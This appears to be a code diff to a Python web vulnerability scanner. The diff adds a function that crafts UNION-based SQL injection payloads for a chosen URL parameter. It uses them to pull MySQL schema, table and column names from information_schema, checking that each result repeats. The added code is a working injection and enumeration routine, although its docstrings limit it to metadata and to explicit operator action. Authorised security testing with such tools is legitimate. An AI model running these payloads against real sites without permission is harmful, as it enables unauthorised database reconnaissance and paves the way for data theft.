@@ -382,6 +382,148 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
                                fingerprint_confidence, tuple(techniques), tuple(events))
 
 
+@dataclass(frozen=True, slots=True)
+class MySQLMetadataResult:
+    """Bounded, repeatable MySQL schema metadata; never contains application rows."""
+
+    database_name: str
+    schemas: tuple[str, ...]
+    tables: tuple[str, ...]
+    columns: tuple[tuple[str, str], ...]
+    evidence: tuple[dict, ...]
+
+
+def _mysql_metadata_union_value(
+    selected: str, context: SqlParameterContext, expression: str, union_columns: int
+) -> str:
+    if not 1 <= union_columns <= MAX_UNION_COLUMNS:
+        raise ValueError("UNION column count is outside the supported bound.")
+    if context.context in {"single_quoted_string", "unquoted_token"}:
+        prefix = selected + "' UNION ALL SELECT "
+    elif context.context == "double_quoted_string":
+        prefix = selected + '" UNION ALL SELECT '
+    else:
+        prefix = selected + " UNION ALL SELECT "
+    values = [expression] + ["NULL"] * (union_columns - 1)
+    return prefix + ",".join(values) + "-- "
+
+
+def _mysql_metadata_value(
+    observation: ScannerObservation, marker: str, submitted_value: str
+) -> str | None:
+    """Extract only a separately rendered marker value, never a reflected query."""
+    from html import unescape
+    body = unescape(observation.body.decode("utf-8", errors="replace"))
+    reflected_forms = (
+        submitted_value,
+        submitted_value.replace(" ", "+"),
+        submitted_value.replace(" ", "%20"),
+    )
+    for reflected in reflected_forms:
+        if reflected:
+            body = body.replace(reflected, "")
+    match = re.search(re.escape(marker) + r"([^<\r\n]{0,4096})", body, re.I)
+    if not match:
+        return None
+    return " ".join(match.group(1).split()).strip()[:4096]
+
+
+def enumerate_mysql_metadata(
+    url: str,
+    parameter: str,
+    request: Callable[[str], ScannerObservation],
+    *,
+    union_columns: int,
+    database_name: str,
+    table_name: str | None = None,
+    payload_callback: Callable[[str, str, int, int], None] | None = None,
+) -> MySQLMetadataResult:
+    """Explicitly enumerate bounded MySQL schema/table/column metadata.
+
+    This function is separate from detection and must only be invoked by an
+    operator after SQLi verification and an explicit metadata-enumeration action.
+    It queries information_schema metadata only, never application-table rows.
+    """
+    if not isinstance(database_name, str) or not database_name or len(database_name) > 128:
+        raise ValueError("Select a valid database name before metadata enumeration.")
+    if table_name is not None and (
+        not isinstance(table_name, str) or not table_name or len(table_name.encode("utf-8")) > 64
+    ):
+        raise ValueError("Select a valid table name before column enumeration.")
+    pairs = parse_qsl(urlsplit(url).query, keep_blank_values=True, max_num_fields=256)
+    selected = next((value for name, value in pairs if name == parameter), None)
+    if selected is None:
+        raise ValueError("Selected parameter is absent from URL.")
+    context = classify_parameter_context(parameter, selected)
+    if not 1 <= union_columns <= MAX_UNION_COLUMNS:
+        raise ValueError("UNION column count is outside the supported bound.")
+
+    def run_query(label: str, marker: str, expression: str, repetition: int) -> str:
+        value = _mysql_metadata_union_value(selected, context, expression, union_columns)
+        extracted_values = []
+        for attempt in (1, 2):
+            observation = request(_make_url(url, parameter, value))
+            if payload_callback is not None:
+                payload_callback("enumeration", value, repetition + attempt - 1, observation.status_code)
+            extracted = _mysql_metadata_value(observation, marker, value)
+            if extracted is None:
+                raise ValueError(f"MySQL {label} metadata was not returned; result is inconclusive.")
+            extracted_values.append(extracted)
+        if extracted_values[0] != extracted_values[1]:
+            raise ValueError(f"MySQL {label} metadata was not repeatable; result is inconclusive.")
+        return extracted_values[0]
+
+    database_hex = database_name.encode("utf-8").hex()
+    schemas_expr = (
+        "CONCAT('SWARM_SCHEMAS:',COALESCE((SELECT GROUP_CONCAT(schema_name "
+        "ORDER BY schema_name SEPARATOR 0x2c) FROM (SELECT schema_name "
+        "FROM information_schema.schemata ORDER BY schema_name LIMIT 50) "
+        "AS swarm_schema_rows),''))"
+    )
+    tables_expr = (
+        "CONCAT('SWARM_TABLES:',COALESCE((SELECT GROUP_CONCAT(table_name "
+        "ORDER BY table_name SEPARATOR 0x2c) FROM (SELECT table_name "
+        f"FROM information_schema.tables WHERE table_schema=0x{database_hex} "
+        "ORDER BY table_name LIMIT 100) AS swarm_table_rows),''))"
+    )
+    schema_raw = run_query("schema", "SWARM_SCHEMAS:", schemas_expr, 1)
+    tables_raw = run_query("table", "SWARM_TABLES:", tables_expr, 3)
+    schemas = tuple(dict.fromkeys(item.strip() for item in schema_raw.split(",") if item.strip()))[:50]
+    tables = tuple(dict.fromkeys(item.strip() for item in tables_raw.split(",") if item.strip()))[:100]
+
+    columns: tuple[tuple[str, str], ...] = ()
+    if table_name is not None:
+        table_hex = table_name.encode("utf-8").hex()
+        columns_expr = (
+            "CONCAT('SWARM_COLUMNS:',COALESCE((SELECT GROUP_CONCAT("
+            "CONCAT(column_name,0x3a,column_type) ORDER BY ordinal_position "
+            "SEPARATOR 0x2c) FROM (SELECT column_name,column_type,ordinal_position "
+            "FROM information_schema.columns "
+            f"WHERE table_schema=0x{database_hex} AND table_name=0x{table_hex} "
+            "ORDER BY ordinal_position LIMIT 100) AS swarm_column_rows),''))"
+        )
+        columns_raw = run_query("column", "SWARM_COLUMNS:", columns_expr, 5)
+        parsed = []
+        for item in columns_raw.split(",")[:100]:
+            name, separator, data_type = item.partition(":")
+            if separator and name and data_type:
+                parsed.append((name[:128], data_type[:128]))
+        columns = tuple(parsed)
+
+    return MySQLMetadataResult(
+        database_name=database_name, schemas=schemas, tables=tables, columns=columns,
+        evidence=(
+            {"source": "information_schema.schemata", "limit": 50},
+            {"source": "information_schema.tables", "database": database_name, "limit": 100},
+            *(
+                ({"source": "information_schema.columns", "database": database_name,
+                  "table": table_name, "limit": 100},)
+                if table_name is not None else ()
+            ),
+        ),
+    )
+
+
 def assess_post_parameter(
     url: str,
     parameter: str,
